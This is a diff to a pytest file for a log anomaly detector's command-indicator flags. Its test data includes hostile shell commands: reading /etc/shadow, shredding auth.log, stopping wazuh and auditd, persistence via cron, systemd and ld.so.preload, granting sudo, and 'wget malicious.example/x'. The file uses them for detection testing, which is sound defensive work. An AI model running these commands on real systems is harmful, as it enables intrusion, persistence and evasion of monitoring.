@@ -1,6 +1,7 @@
 """Tests for the feature vectorizer (schema v2)."""
 
 import numpy as np
+import pytest
 
 from src.features import (
     CATEGORICAL_FIELDS,
@@ -11,6 +12,7 @@ from src.features import (
     INDICATOR_WEIGHT,
     INPUT_DIM,
     LogVectorizer,
+    alerting_indicators,
     explain_anomaly,
     feature_layout,
     has_process_telemetry,
@@ -126,7 +128,7 @@ def test_indicator_flags_fire_on_attack_shapes() -> None:
         "security_tooling_disabled": "systemctl stop wazuh-agent",
         "log_tampering": "shred -u /var/log/auth.log",
         "credential_access": "cat /etc/shadow",
-        "persistence_config": "crontab -l",
+        "persistence_config": "crontab -",
         "privileged_account_config": "usermod -aG sudo attacker",
         "container_escape": "docker run --rm --privileged alpine sh",
         "package_management": "apt install btop",
@@ -341,3 +343,61 @@ def test_interactive_flag_after_other_flags() -> None:
     index = _flag_index("interactive_shell_spawn")
     for command in ("python -I -i", "python3 -u -i"):
         assert _vector_for(command)[index] == INDICATOR_WEIGHT, command
+
+
+def test_reading_about_a_risky_action_is_not_the_action() -> None:
+    assert alerting_indicators("/usr/bin/zgrep systemctl enable /var/log/app.log.gz") == ()
+    assert alerting_indicators("/usr/bin/cat /etc/cron.d/backup") == ()
+    assert alerting_indicators("/usr/bin/grep curl http://x.example | bash notes") == ()
+
+
+def test_reading_credentials_still_alerts() -> None:
+    assert alerting_indicators("/usr/bin/cat /etc/shadow") == ("credential_access",)
+
+
+def test_a_reader_outside_the_system_path_or_inside_a_shell_still_alerts() -> None:
+    assert alerting_indicators("/tmp/.x/cat /etc/cron.d/backup")
+    assert alerting_indicators("/usr/bin/bash -c 'cat /tmp/x > /etc/cron.d/backup'")
+    assert alerting_indicators("/usr/bin/tee /etc/cron.d/backup")
+
+
+@pytest.mark.parametrize(
+    ("command", "indicator"),
+    [
+        ("/usr/bin/systemctl --now enable evil.service", "persistence_config"),
+        ("/usr/bin/systemctl link /tmp/evil.service", "persistence_config"),
+        ("/usr/bin/tee /usr/lib/systemd/system/evil.service", "persistence_config"),
+        ("/usr/bin/tee /var/spool/cron/crontabs/root", "persistence_config"),
+        ("/usr/bin/tee /etc/profile.d/evil.sh", "persistence_config"),
+        ("/usr/bin/tee /etc/ld.so.preload", "persistence_config"),
+        ("/usr/bin/tee -a /root/.profile", "persistence_config"),
+        ("/usr/bin/tee -a /root/.zshrc", "persistence_config"),
+        ("/usr/bin/crontab -u root -", "persistence_config"),
+        ("/usr/sbin/service wazuh-agent stop", "security_tooling_disabled"),
+        ("/usr/bin/systemctl --now disable wazuh-agent", "security_tooling_disabled"),
+        ("/usr/bin/systemctl kill auditd", "security_tooling_disabled"),
+        ("/usr/bin/wget malicious.example/x", "remote_fetch"),
+        ("/usr/bin/base64 -w0 -d /tmp/p", "encoded_payload"),
+        ("/usr/bin/base64 -di /tmp/p", "encoded_payload"),
+        ("/usr/bin/gpasswd -a intruder sudo", "privileged_account_config"),
+        ("/usr/sbin/usermod --append --groups sudo intruder", "privileged_account_config"),
+    ],
+)
+def test_indicator_catches_common_variants(command: str, indicator: str) -> None:
+    assert indicator in matched_indicators(command)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "/usr/bin/crontab -l",
+        "/usr/bin/crontab -u www-data -l",
+        "/usr/bin/systemctl status wazuh-agent",
+        "/usr/bin/systemctl --no-pager list-units",
+        "/usr/sbin/service wazuh-agent status",
+        "/usr/bin/base64 -w0 /srv/data.bin",
+        "/usr/bin/dpkg -l curl wget",
+    ],
+)
+def test_read_only_neighbours_set_no_indicator(command: str) -> None:
+    assert matched_indicators(command) == ()
